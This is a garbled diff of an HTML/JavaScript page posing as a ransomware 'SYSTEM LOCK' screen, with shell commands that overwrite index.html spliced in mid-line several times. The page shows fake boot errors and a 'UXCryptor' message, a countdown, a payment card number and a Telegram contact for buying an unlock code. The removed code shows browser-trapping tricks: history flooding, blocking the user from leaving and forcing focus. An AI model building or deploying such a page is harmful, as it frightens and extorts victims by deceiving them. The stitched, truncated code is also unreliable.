@@ -3,71 +3,38 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <link rel="manifest" href="manifest.json" />
-  <meta name="theme-color" content="#000000" />
   <title>SYSTEM LOCK // @Donk_as</title>
   <style>
-    * { box-sizing: border-box; margin: 0; padding: 0; user-select: none; -webkit-user-select: none; }
-    body { min-height: 100vh; font-family: "Courier New", Courier, monospace; background: #000; color: #fff; display: flex; justify-content: center; align-items: center; padding: 14px; overflow-x: hidden; overflow-y: auto; }
-    .screen { display: none; width: 100%; max-width: 1200px; min-height: 92vh; flex-direction: column; align-items: center; text-align: center; }
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body { min-height: 100vh; font-family: "Courier New", Courier, monospace; background: #000; color: #fff; display: flex; justify-content: center; align-items: center; padding: 14px; }
+    .screen { display: none; width: 100%; max-width: 760px; flex-direction: column; align-items: center; text-align: center; }
     .screen.active { display: flex; }
-    .spotted { background: #000; justify-content: space-between; padding: 28px 20px; }
-    .spotted-top { width: 100%; display: flex; justify-content: flex-start; }
-    .boot-logs { text-align: left; font-size: clamp(13px, 2.4vw, 16px); line-height: 1.4; }
-    .spotted-center { margin: auto 0; display: flex; flex-direction: column; align-items: center; gap: 14px; }
-    .eye-svg { width: 82px; height: 44px; }
-    .spotted-title { font-size: clamp(24px, 4.5vw, 34px); letter-spacing: 2px; font-weight: bold; }
-    .reaper { background: #780000; padding: 10px 8px; justify-content: center; align-items: center; min-height: 96vh; width: 100%; }
-    .reaper-wrap { width: 100%; height: 100%; display: flex; justify-content: center; align-items: center; overflow: auto; }
-    .reaper-art { white-space: pre; text-align: left; color: #fff; line-height: 1.0; font-size: clamp(17px, 5.4vw, 34px); font-weight: bold; padding: 4px 6px; }
-    .lock { background: #000; padding: 20px 14px; justify-content: center; }
-    .dm-frame { width: 100%; max-width: 720px; background: #09060e; border: 2px solid #8b3dff; box-shadow: 0 0 24px rgba(139, 61, 255, 0.35); padding: 18px 16px 22px; }
-    .dm-head { font-size: clamp(16px, 3.6vw, 23px); font-weight: bold; color: #e9d5ff; margin-bottom: 10px; }
-    .dm-sub { font-size: clamp(14px, 3vw, 19px); font-weight: bold; color: #c084fc; margin-bottom: 8px; }
-    .dm-contact { font-size: clamp(15px, 3.2vw, 20px); font-weight: bold; color: #f5d0fe; margin-bottom: 14px; }
-    .dm-timer { background: #1b0b36; border: 1px solid #a855f7; color: #f3e8ff; font-size: clamp(17px, 3.8vw, 24px); font-weight: bold; padding: 10px 12px; margin: 0 auto 14px; max-width: 420px; }
-    .dm-stub { font-size: clamp(14px, 3vw, 18px); font-weight: bold; color: #d8b4fe; margin-bottom: 14px; }
-    .dm-input { width: min(360px, 88vw); padding: 10px 12px; font-family: inherit; font-size: clamp(16px, 3.4vw, 21px); font-weight: bold; text-align: center; background: #2e1065; color: #fff; border: 2px solid #a855f7; outline: none; margin-bottom: 14px; user-select: text; -webkit-user-select: text; }
-    .dm-actions { display: flex; gap: 10px; justify-content: center; flex-wrap: wrap; }
-    .dm-btn { padding: 9px 20px; font-family: inherit; font-size: clamp(15px, 3.2vw, 19px); font-weight: bold; background: #3b0764; color: #f3e8ff; border: 2px solid #c084fc; cursor: pointer; }
-    .dm-btn:disabled { opacity: 0.6; cursor: not-allowed; }
-    .dm-status { margin-top: 12px; font-size: clamp(14px, 3vw, 18px); font-weight: bold; color: #e9d5ff; min-height: 22px; word-break: break-word; }
-    .lucky-screen { background: #050a07; justify-content: center; padding: 24px 16px; }
-    .lucky-box { width: 100%; max-width: 680px; background: #071910; border: 2px solid #22c55e; box-shadow: 0 0 28px rgba(34, 197, 94, 0.35); padding: 36px 20px; }
-    .lucky-word { font-size: clamp(38px, 10vw, 72px); font-weight: bold; letter-spacing: 6px; color: #4ade80; }
+    .logs { text-align: left; font-size: 13px; line-height: 1.4; width: 100%; margin-bottom: 20px; }
+    .title { font-size: 26px; font-weight: bold; letter-spacing: 2px; }
+    .reaper-wrap { background: #780000; padding: 18px 10px; width: 100%; display: flex; justify-content: center; align-items: center; overflow-x: auto; }
+    .reaper { white-space: pre; text-align: left; color: #fff; line-height: 1.0; font-size: clamp(11px, 2.7vw, 22px); font-weight: bold; }
+    .box { width: 100%; background: #09060e; border: 2px solid #8b3dff; padding: 20px 14px; }
+    .timer { background: #1b0b36; border: 1px solid #a855f7; padding: 8px; margin: 12px auto; max-width: 240px; font-size: 20px; font-weight: bold; }
+    input { width: min(320px, 85vw); padding: 10px; font-family: inherit; font-size: 16px; text-align: center; background: #2e1065; color: #fff; border: 2px solid #a855f7; margin: 12px 0; }
+    button { padding: 10px 18px; font-family: inherit; font-size: 15px; font-weight: bold; background: #3b0764; color: #fff; border: 2px solid #c084fc; cursor: pointer; margin: 4px; }
+    .status { margin-top: 12px; font-size: 15px; min-height: 22px; word-break: break-word; }
+    .lucky { background: #071910; border: 2px solid #22c55e; color: #4ade80; font-size: 48px; font-weight: bold; padding: 32px 20px; width: 100%; }
   </style>
 </head>
 <body>
-  <section id="s1" class="screen spotted active">
-    <div class="spotted-top">
-      <div class="boot-logs">
-        <div>Booting system...</div>
-        <div>Boot error: 0x03527737</div>
-        <div>Boot error: 0x0266712</div>
-        <div>Boot error: 0x02897593</div>
-        <div>Boot error: 0x01447812</div>
-        <div>Boot error: 0x0150974</div>
-        <div>Boot error: 0x03873700</div>
-        <div>Boot error: 0x0700882</div>
-        <div>Boot error: 0x03803618</div>
-        <div>Memory section at address 0x0424* is locked!</div>
-        <div>Service UXCryptor started.</div>
-      </div>
+  <section id="s1" class="screen active">
+    <div class="logs">
+      <div>Booting system...</div>
+      <div>Boot error: 0x03527737</div>
+      <div>Memory section at address 0x0424* is locked!</div>
+      <div>Service UXCryptor started.</div>
     </div>
-    <div class="spotted-center">
-      <svg class="eye-svg" viewBox="0 0 80 42" fill="none">
-        <path d="M4 21 C18 5, 62 5, 76 21 C62 37, 18 37, 4 21 Z" stroke="#fff" stroke-width="3"/>
-        <circle cx="40" cy="21" r="10" stroke="#fff" stroke-width="3"/>
-        <circle cx="40" cy="21" r="4" fill="#fff"/>
-      </svg>
-      <div class="spotted-title">ВАС ЗАСЕКЛИ</div>
-    </div>
-    <div></div>
+    <div class="title">ВАС ЗАСЕКЛИ</div>
   </section>
 
-  <section id="s2" class="screen reaper">
+  <section id="s2" class="screen">
     <div class="reaper-wrap">
-      <pre class="reaper-art">                ...
+      <pre class="reaper">                ...
                ;::::;
              ;::::; :;
            ;:::::'   :;
@@ -91,225 +58,68 @@
     </div>
   </section>
 
-  <section id="s3" class="screen lock">
-    <div class="dm-frame">
-      <div class="dm-head">SYSTEM LOCK</div>
-      <div class="dm-sub">SYSTEM LOCKED — CONTACT: @Donk_as</div>
-      <div class="dm-contact">USER: @Donk_as</div>
-      <div id="countdown14h" class="dm-timer">14:00:00</div>
-      <div class="dm-stub">карта: 487407003152</div>
-      <div><input id="unlockInput" class="dm-input" type="text" placeholder="Enter code..." autocomplete="off" /></div>
-      <div class="dm-actions">
-        <button id="getKeyBtn" class="dm-btn" type="button">Get Key</button>
-        <button id="unlockBtn" class="dm-btn" type="button">Unlock</button>
+  <section id="s3" class="screen">
+    <div class="box">
+      <div class="title">SYSTEM LOCK</div>
+      <div id="countdown14h" class="timer">14:00:00</div>
+      <div>карта: 487407003152</div>
+      <div><input id="unlockInput" type="text" placeholder="Enter code..." autocomplete="off" /></div>
+      <div>
+        <button id="getKeyBtn" type="button">Get Key</button>
+        <button id="unlockBtn" type="button">Unlock</button>
       </div>
-      <div id="lockStatus" class="dm-status">Attempts left: 3 | @Donk_as</div>
+      <div id="lockStatus" class="status">Attempts left: 3 | @Donk_as</div>
     </div>
   </section>
 
-  <section id="s4" class="screen lucky-screen">
-    <div class="lucky-box">
-      <div class="lucky-word">LUCKY</div>
-    </div>
+  <section id="s4" class="screen">
+    <div class="lucky">LUCKY</div>
   </section>
 
   <script>
     const WORKER_URL = "https://yellow-dust-5.lbvb30571.workers.dev";
-    let currentScreen = 1, wrongTries = 0, remainingSeconds = 14 * 3600, lockActive = false;
-
-    function pushHistoryBurst(count = 10) {
-      for (let i = 0; i < count; i++) {
-        history.pushState({ trap: true, i }, "", location.href);
-      }
-    }
-
-    function keepFocus() {
-      if (lockActive && currentScreen === 3) {
-        const inp = document.getElementById("unlockInput");
-        if (inp && document.activeElement !== inp) {
-          inp.focus();
-        }
-      }
-    }
-
-    function enableMaxTrap() {
-      if (lockActive) return;
-      lockActive = true;
-      pushHistoryBurst(10);
-
-      window.addEventListener("popstate", () => {
-        if (lockActive) {
-          pushHistoryBurst(6);
-          keepFocus();
-        }
-      });
-
-      window.addEventListener("beforeunload", (e) => {
-        if (lockActive) {
-          pushHistoryBurst(4);
-          e.preventDefault();
-          e.returnValue = "";
-          return "";
-        }
-      });
-
-      window.addEventListener("keydown", (e) => {
-        if (!lockActive) return;
-        const inp = document.getElementById("unlockInput");
-        if (document.activeElement !== inp && e.key.length === 1 && !e.ctrlKey && !e.metaKey) {
-          keepFocus();
-        }
-      }, true);
-    }
+    let currentScreen = 1, wrongTries = 0, remainingSeconds = 14 * 3600;
 
     function showScreen(num) {
-      const prev = document.getElementById("s" + currentScreen);
-      const next = document.getElementById("s" + num);
-      if (prev) prev.classList.remove("active");
-      if (next) next.classList.add("active");
-      currentScreen = num;
-      if (num === 3) {
-        enableMaxTrap();
-        keepFocus();
-      }
-    }
-
-    setTimeout(() => {
-      if (currentScreen === 1) {
-        showScreen(2);
-        setTimeout(() => {
-          if (currentScreen === 2) showScreen(3);
-        }, 3500);
-      }
-    }, 3500);
-
-    const timerEl = document.getElementById("countdown14h");
-    setInterval(() => {
-      if (remainingSeconds > 0) {
-        remainingSeconds--;
-      } else {
-        remainingSeconds = 14 * 3600;
-      }
-      const h = String(Math.floor(remainingSeconds / 3600)).padStart(2, "0");
-      const m = String(Math.floor((remainingSeconds % 3600) / 60)).padStart(2, "0");
-      const s = String(remainingSeconds % 60).padStart(2, "0");
-      if (timerEl) timerEl.textContent = `${h}:${m}:${s}`;
-    }, 1000);
-
-    function kickOut() {
-      lockActive = false;
-      try {
-        if (document.fullscreenElement && document.exitFullscreen) {
-          document.exitFullscreen().catch(() => {});
-        }
-      } catch (_) {}
-      document.body.innerHTML = "";
-      window.location.replace("about:blank");
-    }
-
-    function openLuckyScreen() {
-      lockActive = false;
-      document.title = "LUCKY";
-      try {
-        history.replaceState({ unlocked: true }, "", "#lucky");
-      } catch (_) {}
-      showScreen(4);
-    }
-
-    async function requestNewKey() {
-      const status = document.getElementById("lockStatus");
-      const getKeyBtn = document.getElementById("getKeyBtn");
-      if (!status) return;
-      if (getKeyBtn) getKeyBtn.disabled = true;
-      status.textContent = "Sending key to Telegram...";
-
-      try {
-        const res = await fetch(WORKER_URL, {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({ action: "generate" })
-        });
-        const data = await res.json().catch(() => ({}));
-        if (data.sessionToken) {
-          sessionStorage.setItem("spiderLockToken", data.sessionToken);
-        }
-        if (res.ok && data.ok !== false) {
-          status.textContent = "Key sent to Telegram!";
-        } else {
-          status.textContent = data.error || "Worker error while sending key";
-        }
-      }
+      document.querySelectorAll(".screen").for
 cd ~/spider-project && rm -f index.html.save && cat << 'EOF' > index.html
 <!DOCTYPE html>
 <html lang="en">
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <link rel="manifest" href="manifest.json" />
-  <meta name="theme-color" content="#000000" />
   <title>SYSTEM LOCK // @Donk_as</title>
   <style>
-    * { box-sizing: border-box; margin: 0; padding: 0; user-select: none; -webkit-user-select: none; }
-    body { min-height: 100vh; font-family: "Courier New", Courier, monospace; background: #000; color: #fff; display: flex; justify-content: center; align-items: center; padding: 14px; overflow-x: hidden; overflow-y: auto; }
-    .screen { display: none; width: 100%; max-width: 1200px; min-height: 92vh; flex-direction: column; align-items: center; text-align: center; }
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body { min-height: 100vh; font-family: "Courier New", Courier, monospace; background: #000; color: #fff; display: flex; justify-content: center; align-items: center; padding: 14px; }
+    .screen { display: none; width: 100%; max-width: 760px; flex-direction: column; align-items: center; text-align: center; }
     .screen.active { display: flex; }
-    .spotted { background: #000; justify-content: space-between; padding: 28px 20px; }
-    .spotted-top { width: 100%; display: flex; justify-content: flex-start; }
-    .boot-logs { text-align: left; font-size: clamp(13px, 2.4vw, 16px); line-height: 1.4; }
-    .spotted-center { margin: auto 0; display: flex; flex-direction: column; align-items: center; gap: 14px; }
-    .eye-svg { width: 82px; height: 44px; }
-    .spotted-title { font-size: clamp(24px, 4.5vw, 34px); letter-spacing: 2px; font-weight: bold; }
-    .reaper { background: #780000; padding: 10px 8px; justify-content: center; align-items: center; min-height: 96vh; width: 100%; }
-    .reaper-wrap { width: 100%; height: 100%; display: flex; justify-content: center; align-items: center; overflow: auto; }
-    .reaper-art { white-space: pre; text-align: left; color: #fff; line-height: 1.0; font-size: clamp(17px, 5.4vw, 34px); font-weight: bold; padding: 4px 6px; }
-    .lock { background: #000; padding: 20px 14px; justify-content: center; }
-    .dm-frame { width: 100%; max-width: 720px; background: #09060e; border: 2px solid #8b3dff; box-shadow: 0 0 24px rgba(139, 61, 255, 0.35); padding: 18px 16px 22px; }
-    .dm-head { font-size: clamp(16px, 3.6vw, 23px); font-weight: bold; color: #e9d5ff; margin-bottom: 10px; }
-    .dm-sub { font-size: clamp(14px, 3vw, 19px); font-weight: bold; color: #c084fc; margin-bottom: 8px; }
-    .dm-contact { font-size: clamp(15px, 3.2vw, 20px); font-weight: bold; color: #f5d0fe; margin-bottom: 14px; }
-    .dm-timer { background: #1b0b36; border: 1px solid #a855f7; color: #f3e8ff; font-size: clamp(17px, 3.8vw, 24px); font-weight: bold; padding: 10px 12px; margin: 0 auto 14px; max-width: 420px; }
-    .dm-stub { font-size: clamp(14px, 3vw, 18px); font-weight: bold; color: #d8b4fe; margin-bottom: 14px; }
-    .dm-input { width: min(360px, 88vw); padding: 10px 12px; font-family: inherit; font-size: clamp(16px, 3.4vw, 21px); font-weight: bold; text-align: center; background: #2e1065; color: #fff; border: 2px solid #a855f7; outline: none; margin-bottom: 14px; user-select: text; -webkit-user-select: text; }
-    .dm-actions { display: flex; gap: 10px; justify-content: center; flex-wrap: wrap; }
-    .dm-btn { padding: 9px 20px; font-family: inherit; font-size: clamp(15px, 3.2vw, 19px); font-weight: bold; background: #3b0764; color: #f3e8ff; border: 2px solid #c084fc; cursor: pointer; }
-    .dm-btn:disabled { opacity: 0.6; cursor: not-allowed; }
-    .dm-status { margin-top: 12px; font-size: clamp(14px, 3vw, 18px); font-weight: bold; color: #e9d5ff; min-height: 22px; word-break: break-word; }
-    .lucky-screen { background: #050a07; justify-content: center; padding: 24px 16px; }
-    .lucky-box { width: 100%; max-width: 680px; background: #071910; border: 2px solid #22c55e; box-shadow: 0 0 28px rgba(34, 197, 94, 0.35); padding: 36px 20px; }
-    .lucky-word { font-size: clamp(38px, 10vw, 72px); font-weight: bold; letter-spacing: 6px; color: #4ade80; }
+    .logs { text-align: left; font-size: 13px; line-height: 1.4; width: 100%; margin-bottom: 20px; }
+    .title { font-size: 26px; font-weight: bold; letter-spacing: 2px; }
+    .reaper-wrap { background: #780000; padding: 18px 10px; width: 100%; display: flex; justify-content: center; align-items: center; overflow-x: auto; }
+    .reaper { white-space: pre; text-align: left; color: #fff; line-height: 1.0; font-size: clamp(11px, 2.7vw, 22px); font-weight: bold; }
+    .box { width: 100%; background: #09060e; border: 2px solid #8b3dff; padding: 20px 14px; }
+    .timer { background: #1b0b36; border: 1px solid #a855f7; padding: 8px; margin: 12px auto; max-width: 240px; font-size: 20px; font-weight: bold; }
+    input { width: min(320px, 85vw); padding: 10px; font-family: inherit; font-size: 16px; text-align: center; background: #2e1065; color: #fff; border: 2px solid #a855f7; margin: 12px 0; }
+    button { padding: 10px 18px; font-family: inherit; font-size: 15px; font-weight: bold; background: #3b0764; color: #fff; border: 2px solid #c084fc; cursor: pointer; margin: 4px; }
+    .status { margin-top: 12px; font-size: 15px; min-height: 22px; word-break: break-word; }
+    .lucky { background: #071910; border: 2px solid #22c55e; color: #4ade80; font-size: 48px; font-weight: bold; padding: 32px 20px; width: 100%; }
   </style>
 </head>
 <body>
-  <section id="s1" class="screen spotted active">
-    <div class="spotted-top">
-      <div class="boot-logs">
-        <div>Booting system...</div>
-        <div>Boot error: 0x03527737</div>
-        <div>Boot error: 0x0266712</div>
-        <div>Boot error: 0x02897593</div>
-        <div>Boot error: 0x01447812</div>
-        <div>Boot error: 0x0150974</div>
-        <div>Boot error: 0x03873700</div>
-        <div>Boot error: 0x0700882</div>
-        <div>Boot error: 0x03803618</div>
-        <div>Memory section at address 0x0424* is locked!</div>
-        <div>Service UXCryptor started.</div>
-      </div>
+  <section id="s1" class="screen active">
+    <div class="logs">
+      <div>Booting system...</div>
+      <div>Boot error: 0x03527737</div>
+      <div>Memory section at address 0x0424* is locked!</div>
+      <div>Service UXCryptor started.</div>
     </div>
-    <div class="spotted-center">
-      <svg class="eye-svg" viewBox="0 0 80 42" fill="none">
-        <path d="M4 21 C18 5, 62 5, 76 21 C62 37, 18 37, 4 21 Z" stroke="#fff" stroke-width="3"/>
-        <circle cx="40" cy="21" r="10" stroke="#fff" stroke-width="3"/>
-        <circle cx="40" cy="21" r="4" fill="#fff"/>
-      </svg>
-      <div class="spotted-title">ВАС ЗАСЕКЛИ</div>
-    </div>
-    <div></div>
+    <div class="title">ВАС ЗАСЕКЛИ</div>
   </section>
 
-  <section id="s2" class="screen reaper">
+  <section id="s2" class="screen">
     <div class="reaper-wrap">
-      <pre class="reaper-art">                ...
+      <pre class="reaper">                ...
                ;::::;
              ;::::; :;
            ;:::::'   :;
@@ -333,138 +143,157 @@ cd ~/spider-project && rm -f index.html.save && cat << 'EOF' > index.html
     </div>
   </section>
 
-  <section id="s3" class="screen lock">
-    <div class="dm-frame">
-      <div class="dm-head">SYSTEM LOCK</div>
-      <div class="dm-sub">SYSTEM LOCKED — CONTACT: @Donk_as</div>
-      <div class="dm-contact">USER: @Donk_as</div>
-      <div id="countdown14h" class="dm-timer">14:00:00</div>
-      <div class="dm-stub">карта: 487407003152</div>
-      <div><input id="unlockInput" class="dm-input" type="text" placeholder="Enter code..." autocomplete="off" /></div>
-      <div class="dm-actions">
-        <button id="getKeyBtn" class="dm-btn" type="button">Get Key</button>
-        <button id="unlockBtn" class="dm-btn" type="button">Unlock</button>
+  <section id="s3" class="screen">
+    <div class="box">
+      <div class="title">SYSTEM LOCK</div>
+      <div id="countdown14h" class="timer">14:00:00</div>
+      <div>карта: 487407003152</div>
+      <div><input id="unlockInput" type="text" placeholder="Enter code..." autocomplete="off" /></div>
+      <div>
+        <button id="getKeyBtn" type="button">Get Key</button>
+        <button id="unlockBtn" type="button">Unlock</button>
       </div>
-      <div id="lockStatus" class="dm-status">Attempts left: 3 | @Donk_as</div>
+      <div id="lockStatus" class="status">Attempts left: 3 | @Donk_as</div>
     </div>
   </section>
 
-  <section id="s4" class="screen lucky-screen">
-    <div class="lucky-box">
-      <div class="lucky-word">LUCKY</div>
-    </div>
+  <section id="s4" class="screen">
+    <div class="lucky">LUCKY</div>
   </section>
 
   <script>
     const WORKER_URL = "https://yellow-dust-5.lbvb30571.workers.dev";
-    let currentScreen = 1, wrongTries = 0, remainingSeconds = 14 * 3600, lockActive = false;
-
-    function pushHistoryBurst(count = 10) {
-      for (let i = 0; i < count; i++) {
-        history.pushState({ trap: true, i }, "", location.href);
-      }
-    }
-
-    function keepFocus() {
-      if (lockActive && currentScreen === 3) {
-        const inp = document.getElementById("unlockInput");
-        if (inp && document.activeElement !== inp) {
-          inp.focus();
-        }
-      }
-    }
-
-    function enableMaxTrap() {
-      if (lockActive) return;
-      lockActive = true;
-      pushHistoryBurst(10);
-
-      window.addEventListener("popstate", () => {
-        if (lockActive) {
-          pushHistoryBurst(6);
-          keepFocus();
-        }
-      });
-
-      window.addEventListener("beforeunload", (e) => {
-        if (lockActive) {
-          pushHistoryBurst(4);
-          e.preventDefault();
-          e.returnValue = "";
-          return "";
-        }
-      });
-
-      window.addEventListener("keydown", (e) => {
-        if (!lockActive) return;
-        const inp = document.getElementById("unlockInput");
-        if (document.activeElement !== inp && e.key.length === 1 && !e.ctrlKey && !e.metaKey) {
-          keepFocus();
-        }
-      }, true);
-    }
+    let currentScreen = 1, wrongTries = 0, remainingSeconds = 14 * 3600;
 
     function showScreen(num) {
-      const prev = document.getElementById("s" + currentScreen);
-      const next = document.getElementById("s" + num);
-      if (prev) prev.classList.remove("active");
-      if (next) next.classList.add("active");
+      document.querySelectorAll(".screen").forEach((el) => el.classList.remove("active"));
+      document.getElementById("s" + num)?.classList.add("active");
       currentScreen = num;
-      if (num === 3) {
-        enableMaxTrap();
-        keepFocus();
-      }
     }
 
     setTimeout(() => {
       if (currentScreen === 1) {
         showScreen(2);
-        setTimeout(() => {
-          if (currentScreen === 2) showScreen(3);
-        }, 3500);
+        setTimeout(() => { if (currentScreen === 2) showScreen(3); }, 3500);
       }
     }, 3500);
 
     const timerEl = document.getElementById("countdown14h");
     setInterval(() => {
-      if (remainingSeconds > 0) {
-        remainingSeconds--;
-      } else {
-        remainingSeconds = 14 * 3600;
+      remainingSeconds = remainingSeconds > 0 ? remainingSeconds - 1 : 14 * 3600;
+      const h = String(Math.floor(remainingSeconds / 3600)).padStart(2, "0");
+      const m = String(Math.floor((remainingSeconds % 3600) / 60)).padStart(
+cd ~/spider-project && rm -f index.html.save && cat << 'EOF' > index.html
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>SYSTEM LOCK // @Donk_as</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body { min-height: 100vh; font-family: "Courier New", Courier, monospace; background: #000; color: #fff; display: flex; justify-content: center; align-items: center; padding: 14px; }
+    .screen { display: none; width: 100%; max-width: 760px; flex-direction: column; align-items: center; text-align: center; }
+    .screen.active { display: flex; }
+    .logs { text-align: left; font-size: 13px; line-height: 1.4; width: 100%; margin-bottom: 20px; }
+    .title { font-size: 26px; font-weight: bold; letter-spacing: 2px; }
+    .reaper-wrap { background: #780000; padding: 18px 10px; width: 100%; display: flex; justify-content: center; align-items: center; overflow-x: auto; }
+    .reaper { white-space: pre; text-align: left; color: #fff; line-height: 1.0; font-size: clamp(11px, 2.7vw, 22px); font-weight: bold; }
+    .box { width: 100%; background: #09060e; border: 2px solid #8b3dff; padding: 20px 14px; }
+    .timer { background: #1b0b36; border: 1px solid #a855f7; padding: 8px; margin: 12px auto; max-width: 240px; font-size: 20px; font-weight: bold; }
+    input { width: min(320px, 85vw); padding: 10px; font-family: inherit; font-size: 16px; text-align: center; background: #2e1065; color: #fff; border: 2px solid #a855f7; margin: 12px 0; }
+    button { padding: 10px 18px; font-family: inherit; font-size: 15px; font-weight: bold; background: #3b0764; color: #fff; border: 2px solid #c084fc; cursor: pointer; margin: 4px; }
+    .status { margin-top: 12px; font-size: 15px; min-height: 22px; word-break: break-word; }
+    .lucky { background: #071910; border: 2px solid #22c55e; color: #4ade80; font-size: 48px; font-weight: bold; padding: 32px 20px; width: 100%; }
+  </style>
+</head>
+<body>
+  <section id="s1" class="screen active">
+    <div class="logs">
+      <div>Booting system...</div>
+      <div>Boot error: 0x03527737</div>
+      <div>Memory section at address 0x0424* is locked!</div>
+      <div>Service UXCryptor started.</div>
+    </div>
+    <div class="title">ВАС ЗАСЕКЛИ</div>
+  </section>
+
+  <section id="s2" class="screen">
+    <div class="reaper-wrap">
+      <pre class="reaper">                ...
+               ;::::;
+             ;::::; :;
+           ;:::::'   :;
+          ;:::::;     ;.
+         ,:::::'       ;           OOO\
+         ::::::;       ;          OOOOO\
+         ;:::::;       ;         OOOOOOOO
+        ,;::::::;     ;'         / OOOOOOO
+      ;:::::::::. ,,,;.         /  / DOOOOOO
+    .';:::::::::::::::::;,     /  /     DOOOO
+   ,::::::;::::::;;;;::::;,   /  /        DOOO
+  ;::::::'::::::;;;::::: ,#/  /          DOOO
+  ::::::::;::::::;;::: ;::#  /            DOOO
+  :::::::::;:::::::: ;::::# /              DOO
+  ::::::::;:::::: ;::::::#/               DOO
+   ::::::::::;; ;:::::::::##                OO
+   :::::::::::;::::::::;:::#                OO
+   :::::::::::::::::;':;::#                O
+    :::::::::::::;' /  / :#
+     :::::::::::;'  /  /   `#</pre>
+    </div>
+  </section>
+
+  <section id="s3" class="screen">
+    <div class="box">
+      <div class="title">SYSTEM LOCK</div>
+      <div id="countdown14h" class="timer">14:00:00</div>
+      <div>карта: 487407003152</div>
+      <div><input id="unlockInput" type="text" placeholder="Enter code..." autocomplete="off" /></div>
+      <div>
+        <button id="getKeyBtn" type="button">Get Key</button>
+        <button id="unlockBtn" type="button">Unlock</button>
+      </div>
+      <div id="lockStatus" class="status">Attempts left: 3 | @Donk_as</div>
+    </div>
+  </section>
+
+  <section id="s4" class="screen">
+    <div class="lucky">LUCKY</div>
+  </section>
+
+  <script>
+    const WORKER_URL = "https://yellow-dust-5.lbvb30571.workers.dev";
+    let currentScreen = 1, wrongTries = 0, remainingSeconds = 14 * 3600;
+
+    function showScreen(num) {
+      document.querySelectorAll(".screen").forEach((el) => el.classList.remove("active"));
+      document.getElementById("s" + num)?.classList.add("active");
+      currentScreen = num;
+    }
+
+    setTimeout(() => {
+      if (currentScreen === 1) {
+        showScreen(2);
+        setTimeout(() => { if (currentScreen === 2) showScreen(3); }, 3500);
       }
+    }, 3500);
+
+    const timerEl = document.getElementById("countdown14h");
+    setInterval(() => {
+      remainingSeconds = remainingSeconds > 0 ? remainingSeconds - 1 : 14 * 3600;
       const h = String(Math.floor(remainingSeconds / 3600)).padStart(2, "0");
       const m = String(Math.floor((remainingSeconds % 3600) / 60)).padStart(2, "0");
       const s = String(remainingSeconds % 60).padStart(2, "0");
       if (timerEl) timerEl.textContent = `${h}:${m}:${s}`;
     }, 1000);
 
-    function kickOut() {
-      lockActive = false;
-      try {
-        if (document.fullscreenElement && document.exitFullscreen) {
-          document.exitFullscreen().catch(() => {});
-        }
-      } catch (_) {}
-      document.body.innerHTML = "";
-      window.location.replace("about:blank");
-    }
-
-    function openLuckyScreen() {
-      lockActive = false;
-      document.title = "LUCKY";
-      try {
-        history.replaceState({ unlocked: true }, "", "#lucky");
-      } catch (_) {}
-      showScreen(4);
-    }
-
     async function requestNewKey() {
       const status = document.getElementById("lockStatus");
-      const getKeyBtn = document.getElementById("getKeyBtn");
+      const btn = document.getElementById("getKeyBtn");
       if (!status) return;
-      if (getKeyBtn) getKeyBtn.disabled = true;
+      if (btn) btn.disabled = true;
       status.textContent = "Sending key to Telegram...";
-
       try {
         const res = await fetch(WORKER_URL, {
           method: "POST",
@@ -472,19 +301,12 @@ cd ~/spider-project && rm -f index.html.save && cat << 'EOF' > index.html
           body: JSON.stringify({ action: "generate" })
         });
         const data = await res.json().catch(() => ({}));
-        if (data.sessionToken) {
-          sessionStorage.setItem("spiderLockToken", data.sessionToken);
-        }
-        if (res.ok && data.ok !== false) {
-          status.textContent = "Key sent to Telegram!";
-        } else {
-          status.textContent = data.error || "Worker error while sending key";
-        }
+        if (data.sessionToken) sessionStorage.setItem("spiderLockToken", data.sessionToken);
+        status.textContent = (res.ok && data.ok !== false) ? "Key sent to Telegram!" : (data.error || "Worker error");
       } catch (_) {
-        status.textContent = "Network error connecting to worker";
+        status.textContent = "Network error";
       } finally {
-        if (getKeyBtn) getKeyBtn.disabled = false;
-        setTimeout(keepFocus, 30);
+        if (btn) btn.disabled = false;
       }
     }
 
@@ -495,10 +317,8 @@ cd ~/spider-project && rm -f index.html.save && cat << 'EOF' > index.html
       const code = input.value.trim();
       input.value = "";
       if (!code) return;
-
       const sessionToken = sessionStorage.getItem("spiderLockToken") || "";
       status.textContent = "Checking code...";
-
       try {
         const res = await fetch(WORKER_URL, {
           method: "POST",
@@ -507,19 +327,17 @@ cd ~/spider-project && rm -f index.html.save && cat << 'EOF' > index.html
         });
         const data = await res.json().catch(() => ({}));
         if (res.ok && (data.valid === true || data.ok === true)) {
-          openLuckyScreen();
+          showScreen(4);
           return;
         }
       } catch (_) {}
-
       wrongTries += 1;
       const left = 3 - wrongTries;
       if (wrongTries >= 3) {
-        status.textContent = "3/3 wrong attempts...";
-        setTimeout(kickOut, 250);
+        status.textContent = "3/3 wrong attempts";
+        if (document.getElementById("unlockBtn")) document.getElementById("unlockBtn").disabled = true;
       } else {
-        status.textContent = `Invalid code! Attempts left: ${left} | @Donk_as`;
-        setTimeout(keepFocus, 30);
+        status.textContent = `Invalid code! Attempts left: ${left}`;
       }
     }
 
